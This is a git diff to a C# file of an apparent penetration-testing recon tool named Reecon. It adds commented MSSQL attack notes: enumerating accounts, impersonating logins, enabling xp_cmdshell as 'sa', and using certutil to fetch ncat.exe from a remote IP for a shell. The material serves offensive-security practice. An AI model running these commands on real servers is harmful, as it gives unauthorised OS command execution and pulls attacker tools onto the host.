@@ -40,6 +40,9 @@ namespace Reecon
             // TODO: Implement basic auth'd enumeration (VERSION, DB's, Tables, user privs)
             /*
              
+            // Identify Accounts
+            SELECT name, type_desc, is_disabled FROM sys.server_principals;
+            
             // What can your user do?
             select dp.NAME AS principal_name,
             dp.type_desc AS principal_type_desc,
@@ -72,15 +75,24 @@ namespace Reecon
             
             SELECT distinct b.name FROM sys.server_permissions a INNER JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id WHERE a.permission_name = 'IMPERSONATE'
 
-            // If you can impersonate "sa"
+            // See what your impersonated user can do
+            EXECUTE AS LOGIN = 'whoever'; SELECT name AS ServerRole FROM sys.server_principals WHERE type = 'R' AND IS_SRVROLEMEMBER(name) = 1;
+               
+            // If you can impersonate "sa" (Or another sysadmin)
             EXECUTE AS LOGIN = 'sa';
             EXEC master..sp_configure 'show advanced options', '1'
             RECONFIGURE
             EXEC master..sp_configure 'xp_cmdshell', '1'
             RECONFIGURE
             EXEC master..xp_cmdshell 'whoami' // Rerun at end
+                    
+            EXECUTE AS LOGIN = 'sa'; EXEC master..sp_configure 'show advanced options', '1'; RECONFIGURE; EXEC master..sp_configure 'xp_cmdshell', '1'; RECONFIGURE;
             
+            // Shell
+            EXEC master..xp_cmdshell 'certutil -urlcache -split -f http://10.10.16.20:9003/ncat.exe C:\\ncat.exe';
             
+            // Run it          
+                        
             // Enumerate linked servers
             nxc mssql <ip> -u user -p password -M enum_links
             
